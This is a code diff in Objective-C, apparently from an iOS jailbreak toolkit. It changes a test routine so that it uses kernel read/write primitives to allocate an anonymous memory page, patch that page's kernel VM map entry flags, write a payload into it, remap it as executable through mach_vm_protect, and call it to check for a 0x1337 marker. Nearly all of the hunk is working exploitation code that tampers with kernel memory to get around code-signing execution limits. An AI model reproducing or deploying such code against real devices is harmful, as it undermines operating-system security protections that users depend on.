@@ -3457,23 +3457,94 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
     BOOL mappedExec = remapOK && remapCode == 0 && targetAddr && found &&
         (postFlags & EPFlagCSMAssociated) && (prot & VM_PROT_EXECUTE) &&
         (!protectCalled || protectRet == 0);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPREMAP skip remap marker (mappedExec=%d csm=%u prot=0x%x); "
+        @"running EPANON anon-page exec test",
+        mappedExec, (postFlags & EPFlagCSMAssociated) ? 1 : 0, prot]);
     uint64_t markerRet = 0;
     BOOL markerOK = NO;
-    if (mappedExec) {
-        uint64_t fn = targetAddr + funcOff;
-        NSError *callErr = nil;
-        BOOL callOK = krw_duo_general_call_address(fn, NULL, &markerRet,
-                                                   &callErr);
+    {
+        NSError *ae = nil;
+        uint64_t mmapArgs[8] = {0, 0x4000, 3 /* RW */,
+            0x1002 /* PRIVATE|ANON */, (uint64_t)-1, 0, 0, 0};
+        uint64_t mapAddr = 0;
+        BOOL mapOK = krw_duo_general_call_name("mmap", mmapArgs, &mapAddr,
+                                               &ae);
         TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"EPREMAP marker call fn=0x%llx ok=%d result=0x%llx err=%@",
-            (unsigned long long)fn, callOK,
-            (unsigned long long)markerRet,
-            callErr.localizedDescription ?: @"none"]);
-        markerOK = callOK && (uint32_t)markerRet == 0x5151u;
-    } else if (targetAddr) {
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"EPREMAP skip marker call mappedExec=%d csm=%u prot=0x%x",
-            mappedExec, (flags & EPFlagCSMAssociated) ? 1 : 0, prot]);
+            @"EPANON mmap ok=%d addr=0x%llx err=%@", mapOK,
+            (unsigned long long)mapAddr,
+            ae.localizedDescription ?: @"none"]);
+        if (mapOK && mapAddr && mapAddr <= 0x00007fffffffffffULL) {
+            uint64_t aentry = 0;
+            uint32_t aflags = 0, ascan = 0;
+            BOOL afound = EPFindEntry(kernel, map, mapAddr, &aentry, &aflags,
+                                      &ascan);
+            if (afound) {
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPANON entry=0x%llx scanned=%u %@",
+                    (unsigned long long)aentry, ascan,
+                    EPDescribeFlags(aflags)]);
+                uint32_t aold = 0, anew = 0;
+                BOOL apatch = EPPatchEntryFlags(kernel, aentry, &aold, &anew);
+                uint64_t aback = 0;
+                (void)EPRead(kernel, aentry + EPEntryFlagsOffset, &aback, 8);
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPANON patch ok=%d old=0x%x new=0x%x back=0x%x %@",
+                    apatch, aold, anew, (uint32_t)aback,
+                    EPDescribeFlags((uint32_t)aback)]);
+                if (apatch) {
+                    BOOL wrote = krw_duo_general_write(mapAddr, kEPPayload,
+                                                       sizeof(kEPPayload), &ae);
+                    uint8_t rd[8] = {0};
+                    NSError *re = nil;
+                    BOOL rdOK = krw_duo_general_read(mapAddr, rd, 8, &re);
+                    uint64_t rdb = 0;
+                    memcpy(&rdb, rd, 8);
+                    TCTweakCoreWatcherLog([NSString stringWithFormat:
+                        @"EPANON wrote=%d readOK=%d back=0x%016llx err=%@",
+                        wrote, rdOK, (unsigned long long)rdb,
+                        ae.localizedDescription ?: @"none"]);
+                    uint64_t protArgs[8] = {(uint64_t)sbTaskPort, mapAddr,
+                        0x4000, 0, VM_PROT_READ | VM_PROT_EXECUTE,
+                        0, 0, 0};
+                    uint64_t pRet = ~0ULL;
+                    NSError *pe = nil;
+                    EPMsgbuf mbP = EPMsgbufSnapshot(kernel);
+                    BOOL pOK = krw_duo_general_call_name("mach_vm_protect",
+                        protArgs, &pRet, &pe);
+                    EPLogMsgbufDelta(kernel, mbP, @"EPANON_PROT");
+                    uint64_t aback2 = 0;
+                    (void)EPRead(kernel, aentry + EPEntryFlagsOffset,
+                                 &aback2, 8);
+                    TCTweakCoreWatcherLog([NSString stringWithFormat:
+                        @"EPANON protect ok=%d ret=0x%x post=0x%x %@",
+                        pOK, (uint32_t)pRet, (uint32_t)aback2,
+                        EPDescribeFlags((uint32_t)aback2)]);
+                    if (pOK && (uint32_t)pRet == 0 &&
+                        (((uint32_t)aback2 & EPFlagProtMask) >> EPFlagProtShift) ==
+                            (VM_PROT_READ | VM_PROT_EXECUTE)) {
+                        uint64_t ares = 0;
+                        NSError *ce = nil;
+                        BOOL cOK = krw_duo_general_call_address(mapAddr, NULL,
+                                                                &ares, &ce);
+                        TCTweakCoreWatcherLog([NSString stringWithFormat:
+                            @"EPANON call ok=%d result=0x%llx err=%@",
+                            cOK, (unsigned long long)ares,
+                            ce.localizedDescription ?: @"none"]);
+                        if (cOK && (uint32_t)ares == 0x1337u) {
+                            markerOK = YES;
+                            markerRet = ares;
+                            entry = aentry;
+                            flags = aflags;
+                            targetAddr = mapAddr;
+                        }
+                    }
+                }
+            } else {
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPANON entry lookup failed scanned=%u", ascan]);
+            }
+        }
     }
     {
         uint64_t freeArgs[8] = {scratch, 0, 0, 0, 0, 0, 0, 0};
